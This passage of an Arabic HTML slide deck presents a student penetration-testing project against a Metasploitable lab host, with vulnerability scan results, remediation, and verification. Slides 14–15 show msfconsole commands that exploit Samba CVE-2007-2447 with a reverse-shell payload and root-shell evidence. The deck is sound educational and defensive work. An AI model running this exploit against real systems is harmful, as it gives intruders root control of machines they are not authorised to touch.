+      <text x="155.0" y="153.0" text-anchor="middle" fill="#e8eefc" font-family="Tajawal" font-size="65" font-weight="900">160</text>
+      <text x="155.0" y="189.0" text-anchor="middle" fill="#94a3b8" font-family="Tajawal" font-size="19">ثغرة مكتشفة</text>
+    </svg>
+      <div class="legs"><div class="leg"><span style="background:#fb7185"></span><b>حرجة</b><em>11</em></div><div class="leg"><span style="background:#fb923c"></span><b>عالية</b><em>11</em></div><div class="leg"><span style="background:#fbbf24"></span><b>متوسطة</b><em>40</em></div><div class="leg"><span style="background:#34d399"></span><b>منخفضة</b><em>6</em></div><div class="leg"><span style="background:#60a5fa"></span><b>معلوماتية</b><em>92</em></div></div></div>
+    <div class="sev-cards">
+      <div class="sev-card crit"><span>حرجة</span><b>11</b><small>CVSS 9.0 – 10.0 · 7%</small></div>
+      <div class="sev-card high"><span>عالية</span><b>11</b><small>CVSS 7.0 – 8.9 · 7%</small></div>
+      <div class="sev-card med"><span>متوسطة</span><b>40</b><small>CVSS 4.0 – 6.9 · 25%</small></div>
+      <div class="sev-card low"><span>منخفضة</span><b>6</b><small>CVSS 0.1 – 3.9 · 4%</small></div>
+    </div>
+  </div>
+  <div class="sev-bars"><h3>أعلى الثغرات حسب CVSS</h3><div class="hbar"><div class="hbar-top"><b>Distributed Ruby (dRuby/DRb) Multiple RCE Vulnerabil</b><span>10.0</span></div>
+      <div class="track"><div class="fill" style="width:100.0%;background:#fb7185"></div></div></div><div class="hbar"><div class="hbar-top"><b>Operating System (OS) End of Life (EOL) Detection</b><span>10.0</span></div>
+      <div class="track"><div class="fill" style="width:100.0%;background:#fb7185"></div></div></div><div class="hbar"><div class="hbar-top"><b>Possible Backdoor: Ingreslock</b><span>10.0</span></div>
+      <div class="track"><div class="fill" style="width:100.0%;background:#fb7185"></div></div></div><div class="hbar"><div class="hbar-top"><b>TWiki &lt; 4.2.4 Multiple XSS / Command Execution Vulne</b><span>10.0</span></div>
+      <div class="track"><div class="fill" style="width:100.0%;background:#fb7185"></div></div></div><div class="hbar"><div class="hbar-top"><b>The rexec service is running</b><span>10.0</span></div>
+      <div class="track"><div class="fill" style="width:100.0%;background:#fb7185"></div></div></div><div class="hbar"><div class="hbar-top"><b>rlogin Passwordless Login</b><span>10.0</span></div>
+      <div class="track"><div class="fill" style="width:100.0%;background:#fb7185"></div></div></div><div class="hbar"><div class="hbar-top"><b>Apache Tomcat AJP RCE Vulnerability (Ghostcat) - Act</b><span>9.8</span></div>
+      <div class="track"><div class="fill" style="width:98.0%;background:#fb7185"></div></div></div></div>
+  <div class="callout wide"><b>الخلاصة:</b> وجود 11 ثغرة حرجة يكفي لتصنيف الهدف بالكامل «حرجًا» — لا نحتاج إلى تجميع عدة ثغرات لبناء مسار هجوم.</div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="12">
+  <div class="bg-grid"></div><div class="orb orb-c"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">المرحلة 03 · التفاصيل</div>
+      <div class="s-num">12 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>أبرز الثغرات القابلة للاستغلال</h2><p>مرتبة حسب الخطورة — الاسم وCVE والمنفذ ودرجة CVSS</p></div>
+  <div class="table-card">
+    <table class="vtable"><thead><tr><th>CVSS</th><th>الثغرة</th><th>CVE</th><th>المنفذ</th><th>التصنيف</th></tr></thead>
+    <tbody><tr><td><span class="score" style="color:#fb7185">10.0</span></td>
+      <td class="vname">Distributed Ruby (dRuby/DRb) Multiple RCE Vulnerabilities</td><td class="mono">—</td>
+      <td class="mono">8787/tcp</td>
+      <td><span class="badge crit">حرجة</span></td></tr><tr><td><span class="score" style="color:#fb7185">10.0</span></td>
+      <td class="vname">Operating System (OS) End of Life (EOL) Detection</td><td class="mono">—</td>
+      <td class="mono">general/tcp</td>
+      <td><span class="badge crit">حرجة</span></td></tr><tr><td><span class="score" style="color:#fb7185">10.0</span></td>
+      <td class="vname">Possible Backdoor: Ingreslock</td><td class="mono">—</td>
+      <td class="mono">1524/tcp</td>
+      <td><span class="badge crit">حرجة</span></td></tr><tr><td><span class="score" style="color:#fb7185">10.0</span></td>
+      <td class="vname">TWiki &lt; 4.2.4 Multiple XSS / Command Execution Vulnerabilities</td><td class="mono">CVE-2008-5304, CVE-2008-5305</td>
+      <td class="mono">80/tcp</td>
+      <td><span class="badge crit">حرجة</span></td></tr><tr><td><span class="score" style="color:#fb7185">10.0</span></td>
+      <td class="vname">The rexec service is running</td><td class="mono">CVE-1999-0618</td>
+      <td class="mono">512/tcp</td>
+      <td><span class="badge crit">حرجة</span></td></tr><tr><td><span class="score" style="color:#fb7185">10.0</span></td>
+      <td class="vname">rlogin Passwordless Login</td><td class="mono">—</td>
+      <td class="mono">513/tcp</td>
+      <td><span class="badge crit">حرجة</span></td></tr><tr><td><span class="score" style="color:#fb7185">9.8</span></td>
+      <td class="vname">Apache Tomcat AJP RCE Vulnerability (Ghostcat) - Active Check</td><td class="mono">CVE-2020-1938</td>
+      <td class="mono">8009/tcp</td>
+      <td><span class="badge crit">حرجة</span></td></tr><tr><td><span class="score" style="color:#fb7185">9.8</span></td>
+      <td class="vname">MySQL / MariaDB Default Credentials (MySQL Protocol)</td><td class="mono">CVE-2001-0645, CVE-2002-1809</td>
+      <td class="mono">3306/tcp</td>
+      <td><span class="badge crit">حرجة</span></td></tr><tr><td><span class="score" style="color:#fb7185">9.3</span></td>
+      <td class="vname">DistCC RCE Vulnerability (CVE-2004-2687)</td><td class="mono">CVE-2004-2687</td>
+      <td class="mono">3632/tcp</td>
+      <td><span class="badge crit">حرجة</span></td></tr></tbody></table>
+  </div>
+  <div class="three-col tight">
+    <div class="card "><div class="card-ic" style="--ac:#fb7185">⚑</div>
+      <div><h4>اختيار واعٍ</h4><p>الثغرة المختارة للاختبار يجب أن تكون قابلة للاستغلال عن بُعد وبوحدة Metasploit مستقرة.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#22d3ee">◈</div>
+      <div><h4>ربط المراحل</h4><p>كل ثغرة في الجدول مرتبطة بمنفذ اكتشفه Nmap — لا نتائج عشوائية.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#34d399">▤</div>
+      <div><h4>قابلية المعالجة</h4><p>لكل ثغرة حل مقترح وإجراء تحقق — وليس مجرد وصف للخطر.</p></div></div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="13">
+  <div class="bg-grid"></div><div class="orb orb-a"></div>
+  <div class="vuln-hero">
+    <div class="vuln-hero-copy">
+      <div class="mono cvss-id">CVE-2007-2447 · Samba 3.0.20</div>
+      <h2>تنفيذ أوامر عن بُعد<br><span class="grad">بدون مصادقة… وبصلاحيات root</span></h2>
+      <p>خطأ في معالجة <span class="mono">username map script</span>: يُمرَر اسم المستخدم إلى shell دون تعقيم، ما يسمح بحقن أوامر عبر جلسة SMB عادية.</p>
+    </div>
+    <div class="vuln-badge">CVSS <b>10.0</b><span>NVD · CRITICAL</span></div>
+  </div>
+  <div class="vuln-facts">
+    <div class="fact"><span>المنافذ</span><b class="mono">139 / 445</b></div>
+    <div class="fact"><span>المتطلبات</span><b>بدون بيانات دخول</b></div>
+    <div class="fact"><span>التأثير</span><b class="red">RCE كامل</b></div>
+    <div class="fact"><span>وحدة MSF</span><b class="mono" style="font-size:13px">usermap_script</b></div>
+    <div class="fact"><span>ترتيب MSF</span><b>Excellent</b></div>
+    <div class="fact"><span>OpenVAS NVT</span><b>6.0 · متوسط</b></div>
+  </div>
+  <div class="two-col">
+    <div class="panel"><h3>لماذا هذه الثغرة تحديدًا؟</h3>
+      <ul class="ticks">
+        <li>عن بُعد بالكامل — لا حاجة لجهاز داخل الشبكة.</li>
+        <li>بدون مصادقة — لا كلمات مرور ولا حسابات.</li>
+        <li>تؤدي مباشرة إلى <b>root</b> وليس مستخدمًا محدودًا.</li>
+        <li>وحدة Metasploit مستقرة ومرتبة Excellent.</li>
+        <li>الإصدار مؤكد من Nmap: Samba 3.0.20-Debian.</li>
+      </ul></div>
+    <div class="panel"><h3>سلسلة التحقق</h3>
+      <div class="verify-chain">
+        <div><span>01</span>Nmap يؤكد الإصدار</div>
+        <div><span>02</span>OpenVAS يصنّف CVE</div>
+        <div><span>03</span>Metasploit يطابق الوحدة</div>
+        <div><span>04</span>جلسة root موثّقة</div>
+      </div>
+      <div class="note-box">النتيجة: الثغرة ليست نظرية — تم اختبارها فعليًا داخل المعمل.</div>
+    </div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="14">
+  <div class="bg-grid"></div><div class="orb orb-b"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">المرحلة 04 · اختبار الاستغلال</div>
+      <div class="s-num">14 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>من ثغرة… إلى وحدة جاهزة</h2><p>التحقق من توافق الوحدة مع الإصدار قبل أي تنفيذ</p></div>
+  <div class="msf-wrap">
+    <div class="msf-table">
+      <div class="row"><span>Module</span><b class="mono">exploit/multi/samba/usermap_script</b></div>
+      <div class="row"><span>CVE</span><b class="mono">CVE-2007-2447</b></div>
+      <div class="row"><span>Rank</span><b class="green">Excellent</b></div>
+      <div class="row"><span>Payload</span><b class="mono">cmd/unix/reverse</b></div>
+      <div class="row"><span>RHOSTS</span><b class="mono">172.28.0.10</b></div>
+      <div class="row"><span>LHOST : LPORT</span><b class="mono">172.28.0.1 : 4445</b></div>
+      <div class="row"><span>Privileged</span><b class="red">Yes · root</b></div>
+    </div>
+    <div class="msf-code">
+      <div class="cmd-bar"><span class="dots"><i></i><i></i><i></i></span><span>msfconsole 6.4.135</span></div>
+      <pre dir="ltr"><span class="red">msf6</span> &gt; use exploit/multi/samba/usermap_script
+<span class="red">msf6</span> exploit &gt; set RHOSTS 172.28.0.10
+<span class="red">msf6</span> exploit &gt; set LHOST 172.28.0.1
+<span class="red">msf6</span> exploit &gt; set LPORT 4445
+<span class="red">msf6</span> exploit &gt; set PAYLOAD cmd/unix/reverse
+<span class="red">msf6</span> exploit &gt; <span class="white b">run</span>
+
+<span class="blue">[*]</span> Started reverse TCP double handler…
+<span class="blue">[*]</span> Command injection using: <span class="yellow">nohup</span>
+<span class="green b">[+] Command shell session 1 opened</span></pre>
+    </div>
+  </div>
+  <div class="three-col tight">
+    <div class="card "><div class="card-ic" style="--ac:#34d399">✓</div>
+      <div><h4>توافق الإصدار</h4><p>Nmap أكد Samba 3.0.20-Debian — الإصدار المصاب بالضبط.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#22d3ee">✓</div>
+      <div><h4>توافق الثغرة</h4><p>OpenVAS أكّد CVE-2007-2447 على المنفذ 445 — NVT 6.0.</p></div></div>
+    <div class="card "><div class="card-ic" style="--ac:#a78bfa">✓</div>
+      <div><h4>توافق الوحدة</h4><p>الوحدة تدعم 3.0.20 وتستخدم نفس مسار الحقن.</p></div></div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="15">
+  <div class="bg-grid"></div><div class="orb orb-a"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">المرحلة 04 · الدليل</div>
+      <div class="s-num">15 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>النتيجة: uid=0(root)</h2><p>جلسة أوامر عكسية على الهدف — دليل تنفيذ حقيقي وليس محاكاة</p></div>
+  <div class="root-wrap">
+    <div class="shot root-shot"><img src="file:///home/kali/cyberlab/evidence/msf_terminal.png" alt="metasploit root session">
+      <div class="shot-tag">Metasploit · Command shell session 1</div></div>
+    <div class="root-side">
+      <div class="root-big"><span>UID</span><b>0</b><small>root</small></div>
+      <div class="check-line"><span>✓</span><div><b>id</b><small class="mono">uid=0(root) gid=0(root)</small></div></div>
+      <div class="check-line"><span>✓</span><div><b>hostname</b><small class="mono">metasploitable</small></div></div>
+      <div class="check-line"><span>✓</span><div><b>/etc/passwd</b><small class="mono">root:x:0:0:root:/root:/bin/bash</small></div></div>
+      <div class="check-line"><span>✓</span><div><b>uname -a</b><small class="mono">Linux metasploitable x86_64</small></div></div>
+      <div class="callout wide danger"><b>ماذا يعني root؟</b> قراءة كل الملفات، تعديل الخدمات، إنشاء حسابات، وزرع استمرارية — سيطرة كاملة على الهدف.</div>
+    </div>
+  </div>
+  <div class="timeline-mini">
+    <div><b>15:12:38</b><span>بدء الجلسة</span></div><div class="tl-line"></div>
+    <div><b>&lt; 1 ثانية</b><span>الحقن والاتصال العكسي</span></div><div class="tl-line"></div>
+    <div><b>uid=0</b><span>تأكيد الصلاحيات</span></div><div class="tl-line"></div>
+    <div><b>Done</b><span>توثيق كامل</span></div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="16">
+  <div class="bg-grid"></div><div class="orb orb-b"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">تحليل المسار</div>
+      <div class="s-num">16 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>سلسلة هجوم واحدة… بدون خطوة معقدة</h2><p>من أول حزمة إلى جلسة الجذر — كل خطوة مبنية على مخرجات سابقتها</p></div>
+  <div class="chain-row"><div class="chn "><span class="chn-n">01</span><h4>الاستطلاع</h4>
+      <div class="chn-tool mono">Nmap -p-</div><div class="chn-out">25 منفذًا</div><small>96 ث</small></div><div class="chn-arrow">←</div><div class="chn "><span class="chn-n">02</span><h4>تحليل الحركة</h4>
+      <div class="chn-tool mono">Wireshark</div><div class="chn-out">FTP / Telnet</div><small>10.8 ث</small></div><div class="chn-arrow">←</div><div class="chn "><span class="chn-n">03</span><h4>الثغرة</h4>
+      <div class="chn-tool mono">CVE-2007-2447</div><div class="chn-out">CVSS 10.0 (NVD)</div><small>—</small></div><div class="chn-arrow">←</div><div class="chn "><span class="chn-n">04</span><h4>الاستغلال</h4>
+      <div class="chn-tool mono">usermap_script</div><div class="chn-out">جلسة عكسية</div><small>< 1 ث</small></div><div class="chn-arrow">←</div><div class="chn hot"><span class="chn-n">05</span><h4>السيطرة</h4>
+      <div class="chn-tool mono">uid=0(root)</div><div class="chn-out">root shell</div><small>مؤكد</small></div></div>
+  <div class="two-col">
+    <div class="panel"><h3>ما الذي جعل المسار ممكنًا؟</h3>
+      <ul class="ticks">
+        <li>خدمات قديمة بلا تحديثات أمنية منذ سنوات.</li>
+        <li>بروتوكولات نصية تكشف بيانات الدخول.</li>
+        <li>خدمة Samba بإعداد خطير وثغرة معروفة.</li>
+        <li>عدم وجود تقسيم شبكي أو مراقبة تمنع الحركة.</li>
+      </ul></div>
+    <div class="panel"><h3>ما الذي لم نحتج إليه؟</h3>
+      <ul class="cross">
+        <li>لا ثغرة يوم-صفر.</li>
+        <li>لا هندسة اجتماعية أو تصيد.</li>
+        <li>لا كلمة مرور مكسورة.</li>
+        <li>لا وصول مسبق للشبكة الداخلية.</li>
+      </ul>
+      <div class="note-box">الخلاصة: سطح هجوم غير مُدار = اختراق شبه مضمون.</div>
+    </div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="17">
+  <div class="bg-grid"></div><div class="orb orb-a"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">تحليل المخاطر</div>
+      <div class="s-num">17 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>ماذا يعني ذلك للأعمال؟</h2><p>تقييم الأثر على السرية والسلامة والتوافر — وليس مجرد قائمة ثغرات</p></div>
+  <div class="risk-wrap">
+    <div class="risk-gauge">
+      <div class="gauge-svg">
+        <svg viewBox="0 0 300 190" width="300" height="190">
+          <defs><linearGradient id="gg" x1="0" x2="1"><stop offset="0" stop-color="#34d399"/><stop offset=".5" stop-color="#fbbf24"/><stop offset="1" stop-color="#fb7185"/></linearGradient></defs>
+          <path d="M 40 170 A 110 110 0 0 1 260 170" fill="none" stroke="#16213a" stroke-width="22" stroke-linecap="round"/>
+          <path d="M 40 170 A 110 110 0 0 1 259 164" fill="none" stroke="url(#gg)" stroke-width="22" stroke-linecap="round"/>
+          <text x="150" y="142" text-anchor="middle" fill="#e8eefc" font-family="Tajawal" font-size="58" font-weight="900">10.0</text>
+          <text x="150" y="170" text-anchor="middle" fill="#94a3b8" font-family="Tajawal" font-size="14">CVSS — أعلى ثغرة</text>
+        </svg>
+      </div>
+      <div class="verdict">خطورة حرجة</div>
+      <p>ثغرة واحدة قابلة للاستغلال عن بُعد بصلاحيات الجذر تجعل تقييم الهدف بالكامل حرجًا.</p>
+    </div>
+    <div class="cia">
+      <div class="cia-card"><div class="cia-head"><span class="cia-ic red">◉</span><b>السرية</b><span class="badge crit">مرتفع</span></div>
+        <p>بيانات FTP/Telnet مكشوفة، وroot يسمح بقراءة <span class="mono">/etc/shadow</span> وملفات التكوين وقواعد البيانات.</p></div>
+      <div class="cia-card"><div class="cia-head"><span class="cia-ic amber">◈</span><b>السلامة</b><span class="badge high">مرتفع</span></div>
+        <p>تنفيذ أوامر كـ root يسمح بتعديل الملفات والخدمات وزرع أدوات استمرارية أو تعطيل النظام.</p></div>
+      <div class="cia-card"><div class="cia-head"><span class="cia-ic cyan">▤</span><b>التوافر</b><span class="badge med">متوسط</span></div>
+        <p>إمكانية إيقاف الخدمات أو إعادة تشغيل الجهاز — تعطيل كامل لخدمات الهدف.</p></div>
+    </div>
+    <div class="matrix-box">
+      <h3>مصفوفة المخاطر</h3>
+      <div class="matrix">
+        <div class="mcell  " style="--mc:#34d399">منخفض</div><div class="mcell  " style="--mc:#fbbf24">منخفض</div><div class="mcell  " style="--mc:#fb923c">متوسط</div><div class="mcell  " style="--mc:#fb7185">متوسط</div><div class="mcell  " style="--mc:#34d399">منخفض</div><div class="mcell  " style="--mc:#fbbf24">متوسط</div><div class="mcell  " style="--mc:#fb923c">متوسط</div><div class="mcell hot " style="--mc:#fb7185">مرتفع</div><div class="mcell  " style="--mc:#34d399">متوسط</div><div class="mcell  " style="--mc:#fbbf24">متوسط</div><div class="mcell hot " style="--mc:#fb923c">مرتفع</div><div class="mcell hot " style="--mc:#fb7185">حرج</div><div class="mcell  target" style="--mc:#34d399">متوسط</div><div class="mcell hot " style="--mc:#fbbf24">مرتفع</div><div class="mcell hot " style="--mc:#fb923c">حرج</div><div class="mcell hot " style="--mc:#fb7185">حرج<i class="mt">الهدف</i></div>
+      </div>
+      <div class="mx"><span>الأثر ←</span><span>الاحتمالية ←</span></div>
+    </div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="18">
+  <div class="bg-grid"></div><div class="orb orb-c"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">التوصيات</div>
+      <div class="s-num">18 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>خطة المعالجة: أوقف النزيف أولاً</h2><p>ترتيب الأولويات حسب الخطورة والأثر — مع إجراء تحقق لكل بند</p></div>
+  <div class="rec-cols">
+    <div class="rec-col p0"><div class="rec-head"><span>P0</span><div><b>فوري</b><small>أوقف الاستغلال الآن</small></div></div>
+      <div class="rec-item"><b>عطّل username map script</b><span>أو رقِّ Samba إلى إصدار مدعوم</span></div>
+      <div class="rec-item"><b>استبدل vsftpd 2.3.4</b><span>وأغلق منفذ الباب الخلفي 6200</span></div>
+      <div class="rec-item"><b>أغلق bindshell 1524</b><span>وأوقف rsh / rexec / rlogin</span></div>
+      <div class="rec-item"><b>قيّد SMB وTelnet</b><span>بجدار حماية أو تعطيل كامل</span></div>
+      <div class="rec-check"><b>التحقق:</b> اختفاء 1524/6200 وفشل وحدة Samba.</div>
+    </div>
+    <div class="rec-col p1"><div class="rec-head"><span>P1</span><div><b>قريب</b><small>قلّل سطح الهجوم</small></div></div>
+      <div class="rec-item"><b>استبدل FTP/Telnet</b><span>بـ SSH / SFTP مع مفاتيح</span></div>
+      <div class="rec-item"><b>حدّث الخدمات القديمة</b><span>Apache · MySQL · Tomcat · IRC · distccd</span></div>
+      <div class="rec-item"><b>قسّم الشبكة</b><span>VLAN وجدار بين الخدمات</span></div>
+      <div class="rec-item"><b>أزل الحسابات الافتراضية</b><span>وسياسة كلمات مرور قوية</span></div>
+      <div class="rec-check"><b>التحقق:</b> لا USER/PASS ولا Telnet في PCAP جديد.</div>
+    </div>
+    <div class="rec-col p2"><div class="rec-head"><span>P2</span><div><b>تحسين</b><small>ارفع القدرة على الكشف</small></div></div>
+      <div class="rec-item"><b>فعّل IDS/IPS</b><span>تنبيه على SMB الغريب وRCE</span></div>
+      <div class="rec-item"><b>مراقبة وتسجيل مركزي</b><span>مع تنبيهات على الأحداث الحرجة</span></div>
+      <div class="rec-item"><b>إدارة تحديثات دورية</b><span>دورة شهرية موثقة</span></div>
+      <div class="rec-item"><b>اختبار اختراق دوري</b><span>قبل كل إصدار كبير</span></div>
+      <div class="rec-check"><b>التحقق:</b> تنبيه IDS عند أي محاولة SMB غير معتادة.</div>
+    </div>
+  </div>
+  <div class="callout wide success"><b>معيار الإغلاق:</b> اختفاء الثغرات الحرجة من OpenVAS وفشل وحدة Samba في الاختبار التالي — وليس مجرد «تم التحديث».</div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide " data-num="19">
+  <div class="bg-grid"></div><div class="orb orb-b"></div>
+  <header class="s-head">
+      <div class="s-brand"><span class="brand-mark">◈</span><span>CyberLab</span></div>
+      <div class="s-phase">التحقق</div>
+      <div class="s-num">19 <span>/ 20</span></div>
+    </header>
+    <div class="s-title-wrap"><h2>كيف نتأكد أن الإصلاح نجح؟</h2><p>لا يكفي تطبيق الحل — يجب إثبات أنه أغلق المسار فعليًا</p></div>
+  <div class="verify-grid">
+    <div class="vstep"><span class="vn">01</span><h4>Nmap</h4><p>إعادة مسح المنافذ: يجب اختفاء 1524 و6200 وإغلاق الخدمات غير الضرورية.</p><code dir="ltr">nmap -sS -p- 172.28.0.10</code></div>
+    <div class="vstep"><span class="vn">02</span><h4>OpenVAS</h4><p>إعادة الفحص ومقارنة النتائج: صفر ثغرات حرجة، وانخفاض الإجمالي.</p><code dir="ltr">Full and fast · CVSS</code></div>
+    <div class="vstep"><span class="vn">03</span><h4>Metasploit</h4><p>إعادة تشغيل وحدة usermap_script — يجب أن تفشل ولا تفتح جلسة.</p><code dir="ltr">use exploit/multi/samba/usermap_script</code></div>
+    <div class="vstep"><span class="vn">04</span><h4>Wireshark</h4><p>التقاط جديد: لا USER/PASS ولا أوامر Telnet كنص صريح.</p><code dir="ltr">tshark -i &lt;iface&gt; -Y "ftp || telnet"</code></div>
+    <div class="vstep"><span class="vn">05</span><h4>التوثيق</h4><p>تقرير قبل/بعد مع الأدلة وتحديث سجل المخاطر واعتماد الإغلاق.</p><code dir="ltr">before → after report</code></div>
+  </div>
+  <div class="two-col">
+    <div class="panel"><h3>مؤشرات النجاح</h3>
+      <ul class="ticks">
+        <li>لا جلسة root عبر Samba أو vsftpd.</li>
+        <li>تقليل المنافذ المفتوحة إلى الحد الأدنى.</li>
+        <li>اختفاء النقل النصي من الحركة.</li>
+      </ul></div>
+    <div class="panel"><h3>مؤشرات الفشل</h3>
+      <ul class="cross">
+        <li>بقاء أي منفذ خدمة قديمة مكشوفًا.</li>
+        <li>نجاح أي وحدة استغلال سابقة.</li>
+        <li>ظهور بيانات دخول في PCAP جديد.</li>
+      </ul></div>
+  </div>
+  <footer class="s-foot"><span>مقرر أساسيات الأمن السيبراني — المشروع العملي</span>
+      <span class="foot-line"></span><span>Nmap · Wireshark · OpenVAS · Metasploit</span></footer>
+</section><section class="slide end-slide" data-num="20">
+  <div class="bg-grid"></div><div class="orb orb-a"></div><div class="orb orb-c"></div>
+  <div class="end-wrap">
+    <div class="end-badge">الخلاصة</div>
+    <h2>شبكة غير مُدارة…<br><span class="grad">اختراق في دقائق</span></h2>
+    <p class="end-lead">أثبت التقييم أن الوصول إلى <b>root</b> لم يتطلب ثغرة معقدة — بل خدمة قديمة واحدة مكشوفة، وبروتوكولًا نصيًا، وغياب مراقبة.</p>
+    <div class="lessons">
+      <div class="lesson"><span>01</span><b>حدّث الخدمات</b><p>Samba 3.0.20 وvsftpd 2.3.4 كانا كافيين للسيطرة الكاملة.</p></div>
+      <div class="lesson"><span>02</span><b>قلّل سطح الهجوم</b><p>25 منفذًا مفتوحًا = 25 فرصة؛ لا خدمة بلا حاجة.</p></div>
+      <div class="lesson"><span>03</span><b>لا للنقل النصي</b><p>FTP وTelnet كشفا بيانات الدخول أمام أي مستمع.</p></div>
+    </div>
+    <div class="deliverables">
+      <span>Nmap XML</span><span>PCAP</span><span>OpenVAS Report</span><span>MSF Session</span><span>Final Report</span><span>Presentation</span>
+    </div>
+    <div class="end-thanks">شكرًا لاستماعكم — أسئلتكم؟</div>
+    <div class="end-note">جميع الاختبارات نُفّذت على شبكة معملية معزولة ومصرّح بها. لا تُطبّق على أي شبكة دون تصريح كتابي.</div>
+  </div>
+  <footer class="cover-foot"><span>CyberLab · 2026</span><span class="foot-line"></span><span>أساسيات الأمن السيبراني</span></footer>
+</section>
+</body></html>
